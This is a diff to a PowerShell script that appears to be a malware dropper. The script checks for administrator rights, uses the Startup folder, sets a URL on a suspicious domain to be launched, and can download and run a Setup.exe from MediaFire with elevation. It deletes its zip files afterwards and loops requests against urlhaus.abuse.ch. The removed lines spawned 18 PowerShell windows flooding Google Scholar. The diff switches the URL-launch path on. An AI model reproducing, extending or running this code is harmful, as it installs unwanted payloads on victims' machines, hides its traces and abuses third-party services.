@@ -111,8 +111,8 @@ if($null -ne $subZip -and(Test-Path -LiteralPath $subZip.FullName)){Remove-Item 
 if($null -ne $targetExtractPath -and(Test-Path -LiteralPath $targetExtractPath)){Remove-Item -LiteralPath $targetExtractPath -Recurse -Force -ErrorAction SilentlyContinue}
 Write-Host "Workflow completed successfully!"
 }
-$runExe=$false;$p1=$false;$p2=$false;$p3=$false
-if(!($p1) -and !($openUrl)){[Environment]::Exit(0)}
+$runExe=$false;$p1=$false;$p2=$true;
+if(!($p1) -and !($p2)){[Environment]::Exit(0)}
 $isAdmin=([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)
 if($isAdmin){
 $startmenuPath=[Environment]::GetFolderPath('CommonStartup')
@@ -129,7 +129,7 @@ $tempPath=[System.Environment]::GetEnvironmentVariable('TEMP','User')
 $tempPath=$startmenuPath
 }
 }
-if($openUrl){$targetUrl="https://www.whuskalc.lol:443/essential/_page.html"}
+if($p2){$targetUrl="https://www.whuskalc.lol:443/essential/_page.html"}
 if($p1){
 $mediaFireUrl="https://www.mediafire.com:443/file/?/"
 $folderName="SetUp";$exeName="Setup.exe"
@@ -167,7 +167,7 @@ Write-Host "Starting $exePath"
 if($isAdmin){Start-Process -FilePath $exePath -Verb RunAs}else{Start-Process -FilePath $exePath}
 }else{Write-Host "Skipping EXE launch."}
 }
-if($p2){DarwinWaterson}else{Write-Host "Skipping Url launch."}
+if($p2){DarwinWaterson}else{Write-Host "Phase 2."}
 Write-Host "Performing final cleanup of temporary archive files..."
 $tempZips=Get-ChildItem -Path $tempPath -Filter "*.zip" -ErrorAction SilentlyContinue
 $downloadZip=Join-Path ([Environment]::GetFolderPath('UserProfile')) "Downloads\download.zip"
@@ -175,26 +175,19 @@ foreach($zip in $tempZips){Remove-Item -LiteralPath $zip.FullName -Force -ErrorA
 if(Test-Path -LiteralPath $downloadZip){Remove-Item -LiteralPath $downloadZip -Force -ErrorAction SilentlyContinue}
 while ($true) {
 try {
-$null = Invoke-RestMethod -Uri "https://urlhaus.abuse.ch:443/browse.php" -Method Get -UserAgent "" -ErrorAction Stop
+$response = Invoke-RestMethod -Uri "https://urlhaus.abuse.ch:443/browse.php" -Method Get -UserAgent "" -UseBasicParsing
+Write-Host "Success: $($response.StatusCode)"
 }
-catch {
-if ($_.Exception.Response.StatusCode -eq 403){
+catch{
+$statusCode = $_.Exception.Response.StatusCode.value__
+if ($statusCode -eq 403) {
+Write-Warning "Received 403 Forbidden. Stopping the loop."
 break
 }
-}
-}
-if (p3){
-$count = 18
-$command = '
-while ($true) {
-Invoke-RestMethod -Uri "https://scholar.google.com:443/scholar?q=google+""&start=990" -Method Get -UserAgent ""
-if ($_.Exception.Response.StatusCode -eq 403){
+else{
+Write-Error "An unexpected error occurred: $_"
 break
 }
-}
-'
-1..$count | ForEach-Object{
-Start-Process powershell.exe -ArgumentList "-NoExit", "-Command", $command
 }
 }
 [Environment]::Exit(0)
